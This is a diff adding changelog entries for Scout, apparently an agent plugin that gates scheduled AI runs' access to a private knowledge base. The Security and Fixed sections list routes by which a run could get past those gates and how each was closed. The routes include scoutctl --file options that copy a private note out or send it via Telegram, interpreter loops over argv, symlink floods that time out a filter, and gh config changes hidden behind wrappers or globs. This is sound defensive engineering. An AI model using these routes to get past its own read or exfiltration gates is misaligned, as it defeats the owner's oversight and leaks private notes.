+- **A per-tool-call hook that can't start says so in one line again** (`engine/scout/hooks/__main__.py`). The hooks that run through the thin entry `python -m scout.hooks <name>` (`kb-read-label`, `connector-log`, the KB gates and the others it lists) ended in a Python traceback and exit 1 when their module could not be imported or the hook raised. Through `scoutctl hook <name>` the same failure was one line, `scoutctl: internal error: <type>: <message>`, and exit 70. The entry now gives that line and that exit code. The `mcp-tool-gate` deny and the `pre-tool` exit 2 are unchanged, and the hooks.json commands treat every status but 0 and 2 alike, so no call is blocked or let through that wasn't before.
+- **The config parse cache no longer grows without end** (`engine/scout/config.py`). It kept one parse per config file path for the life of the process, including files that had been deleted or had stopped loading. It now holds at most 32 files, drops the one unused longest, and drops a file that has gone or no longer loads as soon as that is found. One command reads two files, so nothing changes there; the bound is for a long-lived process that reads many vaults' configs.
+- **One slow search over MCP no longer holds up every other call** (`engine/scout/mcp_server.py`, `engine/scout/kb/read.py`, `engine/scout/kb/agent_query.py`). `scoutctl mcp serve` ran reads one at a time behind one lock, so a whole-vault `search` left `get`, `list` and the rest waiting until it finished or the 45-second busy error came. Reads now run side by side on four workers, and only proposals still take turns.
+  - **Each call has a time limit.** A call still running after 40 seconds is answered at once with a message to ask again; it keeps running, and the answer it reaches is handed to the same call asked again by the same agent within five minutes, and only while that agent reads with the same view under the same privacy policy: if the owner changes `privacy:` or drops the agent from `privacy.delegates` meanwhile, the retry is answered afresh. The same call asked twice at once runs once, under the same condition. A call that never got a worker in time is told the server is busy and is not run, unless another caller is still waiting for it.
+  - **A search stops at its time budget with what it has.** After 20 seconds it returns the best matches from the notes it got through, marked `partial: true` with `searched_notes` and `notes_in_scope` (the `search` tool's description says so). It reads project, person and topic notes first and the daily `action-items/` lists last, which also rank below a note with the same words. A search whose budget ran out before it read a single note (most often while the privacy index is rebuilt) is a `timed_out` error telling the agent to ask again, never an empty "nothing found".
+  - **When the privacy index is cold, one call rebuilds it.** Calls side by side used to each read every note's head again; now the others wait for the first and read it warm.
+  - **The Python search reads each file once.** Without `rg`, a search now checks the whole file first and scans lines only in files that match, so most files cost one regex pass instead of one per line. `scoutctl mcp serve` says at startup when `rg` isn't on its PATH.
+  - **The server log says where each call's time went**: one line per call with its tool, agent, outcome and milliseconds, split into the privacy labels, the search and reading results, and why the index was cold (`index=missing`, `other-engine:<version>` when two engines share a vault, and so on). It never logs what was searched for or a note's path, and shows an argument such as `scope` or `since` only when it has a shape the tool accepts (else `?`), so a client can't write words or a forged line into the log.
+- **The brains name one plain command where they gave runs a shell script** (#545). A permission rule matches a
+  command by its words, so `Bash(scripts/*)` grants `scripts/git-safe-commit.sh …` but not
+  `SCOUT_LINT_OVERRIDE=… scripts/git-safe-commit.sh …`, and no rule grants a `VAR=$(…)` line, a loop or an `if`
+  block. Each refusal costs a run turns. Now: `scripts/git-safe-commit.sh --lint-override "<why>" …`; the
+  helper also sets the vault's git identity, which was Step 0's `if` block; `scripts/scout-tz.sh local <iso>`
+  converts a connector timestamp to the display zone (it was `TZ="$(scripts/scout-tz.sh)" python3 -c …`);
+  `scoutctl action-items check-continuity` is the count-guard, a 17-line script before; the GitHub scan reads
+  recent PR comments in one `gh api` call instead of a `while read` loop; and `write-session-cost.sh` takes its
+  type from the runner when called with no arguments. A new test fails any phase command with an environment
+  prefix, a variable assignment, a loop, an `if` block or a `${…}` expansion.
+- **A scheduled slot whose run did not happen is offered again, and a missed window no longer ends at midnight** (`engine/scout/scripts/schedule_tick.py`, `engine/scout/schedule.py`). `scoutctl schedule tick` records a slot as fired when it spawns the run, before the run has an outcome. A run that then lost the 30-minute wait for another session's lock, or failed in its first minute before a session started, left the slot spent: nothing offered it again, and the only way to get that run was to start it by hand.
+  - **The tick now reads the run ledger** (`.scout-logs/run-outcomes.jsonl`). A slot already fired for its target is due again when the run of its latest fire ended as `skipped_lock`, as `skipped_lease`, or as `failed` with `auth_race` (the sign-in race), `org_settings` (the organization's settings not loaded yet) or `start_timeout` (no session inside the start timeout). No session started in any of these, so nothing was spent.
+  - **It is bounded.** The slot is offered again 10 minutes after that run ended, only inside its `missed_window_hours`, and twice at most for one target (three runs). `cooldown_minutes` does not delay it: the cooldown spaces runs that happened. The `slot.fired` event of a slot offered again carries `"attempt": 2` or `3`.
+  - **What is not offered again:** a run that started a session (`timeout`, `network`, `rate_limited`, `unknown`), and a run only a person or the next day can unblock (`budget`, `oauth_expired`, `skipped_budget`, `skipped_gates`, `skipped_sandbox`, `skipped_runtime`, `skipped_redundant`). A fire that left no ledger row is treated as still running.
+  - **A missed window crosses midnight.** Only today's target was judged, so a 22:00 slot with a 6-hour window stopped being due at 00:00. Yesterday's target is now judged while its window is open, on a day the slot runs. Outside the window it is ignored, so it adds no `stale-after-window` skips. A window of 24 hours or more does not reach back past midnight, or a Mac that slept through yesterday would run the slot at wake and again at today's target.
+  - **A slot that ran is never offered again.** Every run since the target counts, Run now included. One that happened, or that stopped for a reason that does not clear by itself, ends the offers for that target, so a Run now that fails early after the scheduled run finished does not start a third run.
+- **The KB usage ledger no longer re-appends the same rows on every sessions-index build** (`engine/scout/kb/usage/match.py`, `engine/scout/kb/usage/extract.py`, `engine/scout/kb/usage/collect.py`, `engine/scout/sessions/index.py`, `engine/scout/errors.py`). A session transcript that held a `kb read`, `kb entity` or `kb related` command with a shell word like `~5` (`head -n ~5`), or a write to a file named like `~$report.docx`, made Python's `Path.expanduser` raise `RuntimeError`: the word starts with `~` but names no user's home. That ended the collection after it had appended the rows of the sessions before it and before it saved its checkpoint, so every later build appended those rows again, `.scout-cache/kb-usage.state.json` was never written, and the compaction that would have removed the copies never ran. One install reached a 215 MB ledger of 532,558 rows, 129 of them distinct, and the pre-session step that builds the index slowed down with it. Three changes:
+  - **A `~name` that is no user's home is read as an ordinary relative path.** It no longer raises.
+  - **Each session is collected on its own.** One that fails is counted in `kb_usage_errors`, writes no rows and is tried again on the next build. The others keep their rows and their checkpoint, so nothing is appended twice.
+  - **The error line says where it failed.** `scout: kb usage: RuntimeError` would now read `scout: kb usage: RuntimeError at kb/usage/match.py:20 in vault_rel`: the type, then the engine file, line and function. It still never prints the error's text, which can name a path.
+  - An install that already has a bloated ledger needs no action. The first build after the upgrade saves the checkpoint and compacts the ledger; on the 215 MB ledger that took 5 s and about 700 MB of memory, once.
+- **Two more odd path tokens no longer cost a session its place in the KB usage ledger** (`engine/scout/kb/usage/match.py`). After the fix for a `~word` that is no home, one failing session no longer stops the others, but that session still failed on every index build and its reads were never recorded. Two remaining ways to fail are closed:
+  - **A `~` followed by a NUL byte.** The home lookup raises `ValueError` for it, where a missing user raises `RuntimeError`. It is now left as typed and names no page.
+  - **A path through a symlink loop.** Resolving it raises `RuntimeError` on Python 3.12 and older. It names no page under that root, and the next root is still tried.
+- **`scoutctl kb usage` says where a failed refresh or backfill failed** (`engine/scout/cli.py`): `refresh failed: ValueError at kb/privacy.py:1520 in normalize_rel` in place of the type alone. Still never the exception's text. The helper that writes that location no longer fails itself on a frame whose file can't be resolved (`engine/scout/errors.py`).
+- **The weekly vault maintenance: four corrections from review** (#965).
+  - A mistyped off switch now means off. `vault_maintenance.enabled` set to anything but `true` or `false`
+    (`"false"` in quotes, `0`), or `vault_maintenance: false` written without the mapping, used to leave the
+    weekly run on; it is now off until the value is fixed, and `scoutctl bootstrap doctor` goes on naming the
+    setting and says so. A bad `interval_days` still falls back to 7 days.
+  - `scoutctl bootstrap doctor` no longer calls a pack that is still running a failure. A pack on a Mac that
+    slept part of the way can be going hours after it started; the doctor used to report it as "never started,
+    or was stopped" from the second hour until it finished. It now asks whether a scheduled run holds the
+    command's own lock, and only a start with no end and nothing running counts as failed.
+  - It keeps further away from a slot: about 37 minutes before a slot's time, not 30. The 30 minutes were the
+    pack's timeout alone; the new figure adds up every git call of a run and the time each gets when stopped.
+    After a sleep a slot can still fire beside a pack, which is safe and only slower.
+  - A path outside the vault is hidden from the report wherever it stands in git's message. It was only
+    recognised after a space, a quote or a few other characters, so output of a `pre-auto-gc` hook such as
+    `x >/some/where` or `x|~/some/where` was repeated as it came.
+- **Vault maintenance: colour codes no longer get a path outside the vault into the report** (#966). When
+  `git gc --auto` fails, the report repeats git's last line unless it names a path outside the vault. A
+  `pre-auto-gc` hook that prints in bold or colour puts an escape code right before its path, and the code's
+  last letter made the path read as a relative one, so it was repeated as it came. Escape codes are now taken
+  out first: colour and cursor codes, window titles, and terminal links with their targets. They no longer
+  reach the report or the log either, and a closing colour reset on a line of its own is no longer mistaken
+  for git's last line. A code that is cut short takes the rest of its line with it. The one-byte form of a
+  code is read too when it comes as a bare byte that is not UTF-8; other such bytes still show as `�`.
+  - Reading git's message no longer takes time that grows with the square of a line's length. A line of 40,000
+    `~` took over ten seconds, after git had ended and with the run's lock still held; a line of a million
+    characters now takes under a second.
+
+### Security
+- **A scheduled run can't hand a knowledge-base note to a scoutctl `--file` option** (`engine/scout/kb/other_reads.py`, `engine/scout/kb/live_run.py`, `engine/scout/kb/raw_read.py`). The run gate trusted scoutctl as a reader and skipped it, but `lab understanding set --file`, `lab standing set --file`, `lab experiment plan --file`, `lab experiment finish --result-file|--means-file` and `lab experiment call --prompt-file` read any path raw: a run could copy a private note into a `normal` Lab thread page, past the shared-edit names scan, and `notify telegram --body-file` could send one off the machine. The value of every scoutctl `--file` and `--<what>-file` option is now judged as `cat`'s operand is, in every spelling, from the folder the command runs in and through links. It counts however scoutctl is launched: by any path, as `python -m` any of Scout's modules (`scout.__main__` too), or as any `python -c` or `python -` program, which may load a helper that starts the engine (a folder put on `sys.path`, a `sitecustomize` on `PYTHONPATH`): the `--file` options in such a program's argv, and the value after a `--file` literal in its text, are judged, and, when its text may start the engine itself (it names `scout` as a module or runs code it builds or loads), every word of its argv and every string literal that may be a file's name. The Lab's owner-verb check reads the same arguments. Python's own long options before `-c`/`-m` (`--check-hash-based-pycs never`) no longer hide the launch, and one the gate doesn't know is refused. `-` is stdin only for `notify telegram --body-file` and `connectors custom … --file`; elsewhere it is the file `./-`. A run still writes its prose to a scratch file. Found reviewing #913.
+- **A Lab front page's `standing_covers` no longer names the items it covers** (`engine/scout/lab/ops.py`, `engine/scout/lab/feed.py`). `lab standing set` wrote the keys of every item dated that day into the page's raw frontmatter, a private study's included, where a delegate or an indexer reading a `normal` page could see them; `lab show` withheld them only from its JSON. It now writes a digest of each item's thread, key and title: a reader who can't open a private study would have to guess its title, not just its short id. Pages already written with plain keys still count them.
+
+### Performance
+- **`scoutctl hook connector-log` no longer loads the whole CLI** (`engine/bin/scoutctl`,
+  `engine/scout/hooks/__main__.py`, #927). The plugin has not wired this hook since the Stop hook took
+  over the per-call log, but a vault whose own `.claude/settings.json` still lists it as a PostToolUse
+  hook runs it after every tool call of a scheduled run. The launcher now sends it to the thin hook
+  entry, as it does the gates: one call took about 470 ms before and about 205 ms after on a loaded
+  machine. What it logs, prints and returns is unchanged, and the typer command still works when
+  called directly.
+- **The config is parsed once per process, not on every read** (`engine/scout/config.py`, #925).
+  `load_config` parsed the packaged defaults and the vault's `scout-config.yaml` on every call, 20 to
+  30 ms each time, and one `scoutctl bootstrap doctor` run parsed those two files 18 times on a bare
+  vault. Each file's parse is now kept while its modified time, change time, size and inode stay the
+  same, and every caller gets its own copy. A file written in the last two seconds is never cached,
+  so an edit is always seen. A repeat `load_config` takes about 0.4 ms. The YAML loader itself is
+  unchanged: libyaml's faster loader reads some files differently, and privacy labels depend on the
+  pure one (`engine/scout/yaml_safe.py` says which).
+- **An unchanged session index build no longer opens CLI-only transcripts for their head**
+  (`engine/scout/sessions/transcript.py`, `engine/scout/sessions/index.py`, #368). A CLI-only
+  session's recorded cwd and custom title now come from the transcript parse's own bytes and are
+  kept in the transcript cache's checkpoint, which resumes them on a grown transcript and resolves
+  them again when the head is rewritten. The project-directory precedence is unchanged: the `cwd`
+  that encodes to the project-dir name, then a known directory, then the first `cwd`, then the
+  decoded dir name. The transcript cache moves to version 3, so the first build after the upgrade
+  parses every in-window transcript once. `BuildStats` counts any head still read on its own as
+  `cli_only_heads_read`.
+
+### Documentation
+- Rewrite the knowledge-graph analysis in Field notes (`docs/writing/knowledge-graph-dynamics.html`) as a four-part narrative with drawings of the graph itself, directly labelled charts and a visual scorecard, and add `draw.py`, which lays the graph out for those drawings.
+- Rewrite the mistake-log analysis in Field notes (`docs/writing/mistake-log-analysis.html`) as a four-part narrative: a one-square-per-mistake chart you can filter by cause, directly labelled line and unit charts, example cards for each cause, and a visual scorecard. The page is now built by `docs/writing/mistake-log/build.py` from the published aggregates.
+- **The privacy policy's short version says what Scout actually counts.** Its opening line said Scout collects nothing and has no analytics, while the policy itself describes the website's anonymous page-view count. It now says the plugin and apps collect nothing and send no analytics or telemetry, in `PRIVACY.md`, the site's privacy page and its description, and this README. No code changed: the plugin and apps still send nothing.
+- **`docs/runtimes.md` has rows for Antigravity CLI, Codex CLI and Gemini CLI, filled only from what main shows.** Antigravity CLI's fake-model hook probe passed on agy 1.5.25 (#899), its tier is D until plan 2E's probe proves its hooks, and every run is still refused. Codex CLI and Gemini CLI passed the same probe on codex 0.172.0 and gemini 0.71.1 (findings §8.4) and are not registered yet (#889 is a draft). A new section says where each row's evidence is and what is still in an unmerged PR.
+
+## [0.18.29] - 2026-12-08
+
+### Added
+- Runs on Antigravity now record their usage and denied tool calls. The run's event stream is kept beside its log, `scoutctl budget record-run` writes the run's tokens (unpriced) to the usage tracker, the run ledger counts the calls Scout's gate or Antigravity denied, and run health shows a yellow finding when a slot's last run had any. `scoutctl agent-runtime events` prints a run's summary.
+- A usage limit on one agent runtime now pauses only the slots that use it. An Antigravity quota no longer holds back Claude Code runs, and the other way round. `scoutctl agent-runtime classify` reads a failed run's log by its runtime's own rules.
+- `lab show --json` and `lab list --json` now carry each thread's latest results, running studies and "where it stands", built from the study notes in project research folders.
+- The run ledger now records how each run signed in to Claude (`sign_in`: login, token or environment, with `sign_in_reason` when the runner names one) and how many claude.ai connector tools and servers the run was offered (`claude_ai_tools`, `claude_ai_servers`, counted from its transcript; names are never stored). `scoutctl runs --json` shows them.
+- Run health raises `connectors.off_by_token` (yellow) when scheduled runs sign in with a long-lived token, which never gets your claude.ai connectors (Granola, Slack, Gmail…). It raises `connectors.unavailable` (red) when a run signed in with your Claude login but was offered none. Both read the newest run of the last 7 days, and only when you have claude.ai connectors: an earlier run was offered some, or one was called in the last 30 days. It raises `auth.login_ending` (yellow 5 days ahead, red on the day) before your Claude sign-in for runs ends.
+- `scoutctl auth verify` now says whether the stored long-lived token loads your claude.ai connectors, counted from the same check with no extra model call (`claude_ai_connectors` in `--json`).
+
+### Fixed
+- **The KB read gate's shell pre-filter looks at no more than 128 symbolic links** (`hooks/prefilter.sh`). To see
+  whether a run's command names a link (`cat kk/top.md` with `kk -> knowledge-base`), the filter lists the links
+  in the run's folder, and with `..` in the command those in every folder above it. bash 3.2 copies that list
+  whole for each link it adds, so the cost grew with the square of their number: 4000 links took 3 s, and a few
+  thousand more took the filter past the hook's 15 s timeout, which allows the call. Past 128 links the call now
+  goes to Python, which resolves the command's own paths instead. The link tests also build their vault in a
+  folder of their own, away from the links pytest leaves above `tmp_path`, which had them time out late in CI's
+  full run.
+- **A scheduled run's `gh` calls that change the GitHub CLI's own settings are now refused by the hook too, not only by the run sandbox.** `gh alias set|delete|import`, `gh config set`, `gh auth login|logout|refresh|switch|setup-git` and `gh extension install|upgrade|remove|uninstall|create|browse` name no path, so the hook let them through and only the kernel sandbox stopped them; with the sandbox off they went through. The hook now denies them by name, the way it denies `git config --global`: `gh` by any path or letter case, through wrappers (`sudo`, `timeout`, `env`, `xargs`, `find -exec`), shells, chains and functions, with options before the subcommand (`gh -R owner/repo alias set`), and a subcommand the shell builds from a variable, a brace list or a glob (`gh $SUB set`, `gh {alias,} set`, `gh al?as set`) or one that may split in an option before it (`gh --hostname {github.com,auth} login`, unless the first plain word after it is a command that changes no settings, as in `gh -R $REPO pr list`). `GH_CONFIG_DIR=<folder> gh alias set` or `gh config set` still passes when the folder is a plain absolute path of the run's own and no protected root (one spelled with `$HOME` or `~` is refused, though the run may spell it out), matching the write gate; the variable is followed through every wrapper and `env` in front of gh (`env -u`, `sudo` and `env -i` put gh back in its own folder). `gh` reads keep working (`gh alias list`, `gh config get`, `gh auth status`, `gh auth token`, `gh extension list`, `gh api`, `gh pr view`), and the deny message names them and asks the run to put a needed change in its run notes.
+- Scheduled runs that sign in with your Claude login no longer fail within seconds on "couldn't verify your sign-in with Anthropic yet" when the login's short-lived access token is due at the start of a run.
+  - The write sandbox keeps a run from refreshing that token. So before each run, and before a retry after that error, the wrapper now makes one minimal Claude call outside the sandbox with `scoutctl auth refresh-login`: the cheapest model, no tools, no MCP servers, a 60-second limit. The call refreshes and saves the login first.
+  - It never holds up a run. It's skipped for runs on a long-lived token and for other agent runtimes, and `SCOUT_PRERUN_REFRESH=0` turns it off. `.scout-logs/.claude-sign-in.json` records the outcome as `login_refresh`.
+  - It's a stopgap, not a full fix: an access token lasts about an hour and a half, so a long run (dreaming, research) can still meet the same error partway through, until runs can refresh their sign-in themselves.
+- A switch to a long-lived token no longer reads as an outage of every claude.ai connector. While the newest run got no claude.ai connectors, the connector report raises no alerts for them, and `scoutctl health` raises one finding that names the cause. `connector-health.md` says why they aren't alerted.
+- `scoutctl auth setup-token` and `sign-in` now warn, before anything changes, that runs using a long-lived token get none of your claude.ai connectors. Interactive `setup-token` asks first (`--yes` skips the question), and `auth status` repeats the warning while runs use the token.
+
+## [0.18.28] - 2026-12-08
+
+### Added
+- **The Antigravity CLI adapter can launch a run, and is registered** (`engine/scout/agent_runtimes/antigravity.py`, runtime-agnostic plan 2B). It has a launch line (`agy -p … --output-format stream-json --model … --print-timeout <N>s --settings …`, never agy's own sandbox or `--dangerously-skip-permissions`), `gemini-…` model ids, how agy fails (its `AGY_ERROR` line, sign-in, quota and transient wording, read only from agy's own lines and never from the model's text), its run-process markers for `live_run` (argv[0] `agy` and whole argv tokens, so the Claude desktop app's sessions never count as runs), and a sign-in check through `agy -p /usage` (no model turn, a run's environment, an empty folder). No run can choose it yet: `scoutctl agent-runtime check` refuses it (`tier_too_low`) until a probe proves its hooks, and a real run also waits for the owner's OK of the isolation design. Its default model is `gemini-4-neon-medium`, the owner's pick from `agy models` (agy marks none); `agent_runtimes.antigravity.model` or a slot's `model:` overrides it. `scoutctl agent-runtime exec` now runs the refusal check itself for any runtime other than Claude Code, starts Claude Code only from a `claude` CLI (or a `claude-…` stand-in, or one of its installed versions), and turns an adapter's refused launch into a refusal (exit 3) instead of a traceback.
+- **Scout's gates read Antigravity CLI's tool calls** (`engine/scout/agent_runtimes/antigravity_gate.py`, runtime-agnostic plan 2C). `scoutctl hook pre-tool --agent-runtime antigravity` takes agy's `PreToolUse` payload, puts each call in Claude Code's terms (`run_command` is a Bash call, `read_file` a Read, `write_file` a Write, `edit_file` an Edit, `search_web` a web search) and runs the same gates Claude's `hooks.json` runs, in the same order. Tools that start or steer other agents (`invoke_subagent`, `run_workflow`, `swarm` …) and every tool Scout doesn't class (messages, questions, background tasks, timers, MCP for now) are denied in a scheduled run. A call with an argument agy's declarations don't list for its tool is `unknown` too, so an argument a later agy adds is never left unjudged. Two declared arguments are the owner's alone: a run can't make agy artifacts (`ArtifactMetadata`) or start a command as a daemon (`IsDaemon`), since a run's commands stay in the foreground. A `CommandLine` that isn't a string is refused. Every reply prints a decision, so nothing is left to agy's own permission rules by accident (empty output defers to them, as `allow` does): a deny with its reason, `auto_approve` in a run, `allow` (agy's own rules decide) in the owner's session. The generated `~/.gemini/config/hooks.json` holds only Scout's `scout` key; installing it is the next step, so nothing is written to a real home yet.
+- **The fake-model hook probe covers Antigravity CLI** (`python -m scout.agent_runtimes.hook_probe antigravity`). It starts agy with the run's own flags in a throwaway home, against a scripted local model with a dummy key, in a sandbox that allows only that model's port and can't open a browser or touch the owner's `~/.gemini`. It passes only when Scout's hook denies the probe's shell read of a knowledge-base note. Its tests pin how agy treats a broken hook under a run's flags: every failure blocks the call.
+- `scoutctl agent-runtime install antigravity [--check]` makes the HOME template every scheduled Antigravity CLI run is cloned from: agy's first start (`agy models`, outside the sandbox, no model turn, with its updater off), the first start's logs and conversations removed, and Scout's `scout` key merged into the template's `.gemini/config/hooks.json`, every other key kept. It never writes your own `~/.gemini`, refuses a template with a link where agy would write, and a scheduled run can't run it. `--check` writes nothing in the template and exits 1 when it differs; both report hook files in the vault Scout didn't write.
+- A run on Antigravity CLI is refused (`version_unverified`) while the template's hooks aren't the ones this engine writes, and `scoutctl bootstrap doctor` says how to fix it.
+- `scoutctl bootstrap doctor` and `agent-runtime install --check` check whether a clone of the template is signed in and record the answer. Run health reports `agent_runtime.signed_out` from that record, without starting agy, and a run is refused (`signed_out`) while it says signed out. Neither shows a token or an account name.
+- Antigravity CLI runs see your own git and gh config (`GIT_CONFIG_GLOBAL`, `GH_CONFIG_DIR`), the same GitHub access Claude Code runs have; nothing of ssh, npm or uv. agy never updates itself in a run.
+- A scheduled run on a runtime other than Claude Code is refused unless it is a research run (`mode_needs_connectors`). Briefing, consolidation and dreaming runs read your claude.ai connectors (Gmail, Calendar, Slack, Linear), and only Claude Code has those. A run whose kind can't be told is refused too, and `scoutctl doctor` names each slot that will be skipped.
+- A research run with no tool for its wrap notification's channel skips that notification, says so in its final message, and still succeeds.
+- Antigravity runs follow your `$XDG_CONFIG_HOME` to find your git and gh config, as git and gh do. One that is outside your home folder is ignored.
+- **Pluggable KB backend interface, RelateDB snapshot adapter, and JSONL property-graph export** (`engine/scout/kb/backend.py`, `engine/scout/kb/relate_backend.py`, `engine/scout/kb/export_jsonl.py`). Adds the domain-level `KBBackend` Protocol with `FilesBackend` (reference default) and `RelateBackend` (optional `scout-engine[relate]` extra over per-reader, atomic rebuild-and-swap `.scout-cache/relate/` snapshots with telemetry disabled), plus `scoutctl kb export --format jsonl` joining ontology relationships with resolved body `[[wikilinks]]`. Backends are context managers: inside `with backend:` a RelateDB snapshot is pinned and one read-only connection reused (about 0.2 ms per query instead of about 300 ms), and `close()` releases it. `build(snapshot_sha=...)` refuses a commit other than the working tree's HEAD, multi-path `paths(k>1)` stays fast when the target is unreachable, and the JSONL export no longer tells a restricted reader how many links point at notes hidden from it.
+- Added Phase 2 knowledge-graph evaluation and retrieval capabilities: engine-side `graph_context` precompute in `session-context.json` (`kb.precompute_graph_context` / `SCOUT_KB_GRAPH_CONTEXT`, with automatic fallback to `FilesBackend`), model-facing `scoutctl kb` graph verbs (`neighbors`, `paths`, `backlinks`, `link-gaps`, and `search --ranked`), a three-arm `--arms` backend axis on `eval.sh compare` with graph verb-uptake tracking, and Track R retrieval/citation/abstention/Gate G1 graders, local golden-set seeding (`eval.sh track-r-seed`), and per-question read-only evaluation (`eval.sh track-r-run`).
+- **An agent can propose an edit to a note** (`engine/scout/delegate_proposals.py`, `engine/scout/delegate_review.py`).
+  `scoutctl inbox propose note-edit --path knowledge-base/…/<name>.md --old <text> --new <text>` (repeatable, or
+  `--edits-file`) proposes exact replacements in a note its mirror shows. `inbox apply` never applies one: it waits
+  in `scoutctl inbox review`, shown as a diff, until you accept or reject it. Accepting it checks that each old
+  text was in the delegate's mirror copy, is still in what it would see now, occurs exactly once below the
+  frontmatter, and that the note's frontmatter and privacy label stay as they were; then it writes the edit in
+  one commit. The replacement text can't add links, tags, comments or task checkboxes. `scoutctl inbox revert`
+  puts the note back while it is unchanged since. The edited note keeps its own label, so whoever can read
+  that note reads the change.
+- `scoutctl query changes`, `query list` and `query links`, and the same three tools on `scoutctl mcp serve`: what changed since a time (a duration, a date, or a commit's full sha; only the owner may give other revisions), at most 2000 commits back, with "(subject withheld)" for a subject that names a note the agent can't see, a folder's notes and subfolders, and a note's wikilinks both ways, each within what the asking agent may see.
+- `scoutctl mcp serve --inbox <agent>=<clone>` (or `SCOUT_MCP_INBOXES`): a delegate's agent gets `propose_note_edit`, `propose_observation` and `propose_task_update`, which push a proposal to its inbox for the owner to review. A note edit is checked against the note as the agent is shown it first. The push runs outside the server's lock; one that can't finish returns `pushed: false` and the proposal goes out with the next one. `deploy/mcp/mac-setup.sh` sets the clone up with `SCOUT_MCP_INBOX=<owner>/<repo>`.
+- **`profile: owner` for a delegate: your own always-on agent reads as you** (`engine/scout/kb/privacy.py`). Delegates were built as least-privilege agents for other people's tools, so every local-only path was hidden from all of them, and a folder kept off Agnes with `local_only_add` vanished for your own Claude Duet session too. A delegate listed with `profile: owner`, and trusted once with the new `scoutctl delegate trust <id>` (`untrust` takes it back), now sees private notes and `local_only_add` paths; it still never sees machine plumbing (`local_only.always`), the phone inbox, notes holding someone else's shared content or an agent's unpromoted proposals. `scoutctl query info` and `scoutctl mcp serve` name the view. A delegate mirror takes an owner profile as `include_private` plus `ignore_sync_only` only when both the live and committed config say so and the owner trusted it, and keeps local-only paths home. Any other `profile` value reads as `delegate`, with a warning.
+- **`never:` globs per delegate**: paths one agent never sees, whatever else it may read, in reads and in its mirror, matched whatever the case (`Finance/**` hides `finance/`). A `never:` that isn't a list of globs hides everything from that agent, with a warning. Guide: `docs/query-cli.md`.
+- **`scoutctl mcp serve`: Scout's query verbs as a remote MCP server** (`engine/scout/mcp_server.py`). A Claude chat, a phone or any client that reaches tools only through a connector can now ask Scout: `info`, `search`, `get` and `related`, read-only, over streamable HTTP. Each client gets its own token (`scoutctl mcp token <agent>`; the server keeps only hashes), and the token decides who is asking: a call sees what `scoutctl query --as <agent>` would show that agent, capped by the server's `SCOUT_READER`. The token goes in an `Authorization: Bearer` header, or in the URL path for a claude.ai custom connector, which can't set one. Every call is audited with its agent. `engine/deploy/mcp/` has `mac-setup.sh` (a launchd job serving the vault on the Mac, published with Tailscale Funnel) and a Dockerfile and Fly.io example that serve a delegate mirror; the guide is `docs/mcp-server.md`.
+- **Scout's gates for Codex CLI and Gemini CLI** (`scoutctl hook pre-tool --agent-runtime codex|gemini`).
+  One pre-tool hook turns each CLI's tool call into Claude Code's terms and runs the same MCP, outbound and
+  knowledge-base gates on it. A scheduled run's unknown tools and sub-agents are denied, a direct read of a
+  KB note points at `scoutctl kb read`, and every failure denies. Neither runtime is registered yet, so no run
+  uses them; installing the hook block comes with registration (findings §8.4).
+- **A fake-model probe for both** (`python -m scout.agent_runtimes.hook_probe codex|gemini`): it runs the CLI
+  with a run's own flags against a scripted local endpoint, with no model and no spend, and passes only when
+  Scout's gate denies the probe's read of a canary note.
+- **`scoutctl query`: other agents can ask Scout** (`engine/scout/kb/agent_query.py`). Codex, Gemini CLI,
+  Antigravity, Claude Code outside the plugin or any agent that runs a command calls
+  `scoutctl query info|search|get|related --as <agent>` and gets one versioned JSON envelope back
+  (`schema_version` 1; `--text` for people; exit 0 found, 1 nothing, 2 a bad call, 3 refused). `search`
+  ranks notes by plain words, `get` returns one note by name, alias or path with its freshness, and
+  `related` follows typed relationships. It reads only through the labelled `scoutctl kb` reads: an agent
+  listed under `privacy.delegates` sees what that delegate may, any other agent sees what scout-ask sees
+  outside the vault (no private, local-only or shared-in note), and `SCOUT_READER` in the agent's
+  environment can only be narrowed. The vault comes from configuration, never the cwd. Every call is
+  audited with the agent's name (a new `agent` key in `.scout-logs/kb-reads.jsonl`). Guide:
+  `docs/query-cli.md` at the repository root.
+- `scoutctl auth sign-in --json` runs `claude setup-token` on a terminal of its own, checks the new sign-in with one short Claude call, and only then stores it in the keychain item scheduled runs read; a failed or cancelled attempt leaves the previous sign-in in place. `scoutctl auth verify --json` repeats the check, `scoutctl auth clear --json` reports what it removed, and `scoutctl auth status --json` now carries `schema_version`. No document, log line or event ever carries the token (#894).
+
+### Changed
+- **`bootstrap doctor` no longer tells you to sign in to Antigravity CLI for its runs.** Each agy run has a HOME of its own, so signing in to your own agy doesn't reach a run; the doctor says how that home signs in isn't built yet.
+
+### Fixed
+- In a scheduled run, the KB read gate now judges a program that loops over its operands as it judges one that
+  names them (`sys.argv[1]`): `for p in sys.argv[1:]` (also sliced, `sorted(…)`, `enumerate(…)`, `map(Path, …)`, a
+  comprehension, or a variable set to the list), Ruby's `ARGV.each { |p| … }` and `for p in ARGV`, Node's
+  `for (const p of process.argv.slice(2))` and `.forEach(p => …)`, PHP's `foreach ($argv as $p)`, Lua's
+  `for _, p in ipairs(arg)`, R's `for (p in commandArgs(TRUE))`, and Perl's `shift` (`while (my $p = shift)`,
+  `open(F, shift)`). Before, the loop's variable was a path built at run time, so
+  `python3 - <KB notes> <<EOF … for p in sys.argv[1:]: …` was only recorded as `program_path`, and Perl's
+  `open(F, shift)` was not recorded at all. Now a loop that reads KB operands is denied; one that writes each
+  operand back, all of them KB notes, is an edit (recorded as `kb_edit`); and one that writes them back with an
+  operand outside the KB is denied as a copy out. A loop over operands outside the KB is allowed and no longer
+  recorded. A loop over anything made from the operands another way (the lines of a file an operand names, a list
+  the program adds to) is still a path built at run time (`engine/scout/kb/program_reads.py`,
+  `engine/scout/kb/other_reads.py`).
+- The gate's walk now takes the operands an inline program reads (`-c`, `-e`) from the program as it runs as well as
+  from the command as quoted, where a loop's `[` and a block's `{` are blanked, so the same program is judged the
+  same inline and on stdin (`engine/scout/kb/live_run.py`).
+- In a scheduled run, the KB read gate now judges what an interpreter's program reads: `python3 -c`,
+  `ruby -e`/`-n`/`-p`, `node -e` (and Bun, Deno), `php -r` (and `-B`/`-R`/`-E`), `lua -e`, `Rscript -e`, ipython,
+  groovy, expect, tclsh, jshell and swift, and a program read from stdin (`python3 - <<EOF`, `echo '…' | python3`).
+  A read call (`open()`, `Path(…).read_text()`, `File.read`, `fs.readFileSync`, `file_get_contents`, `io.open`,
+  `readLines` and kin), a copy out, a shell-out (`subprocess.run`, `os.system`, backticks, `execSync`) or the
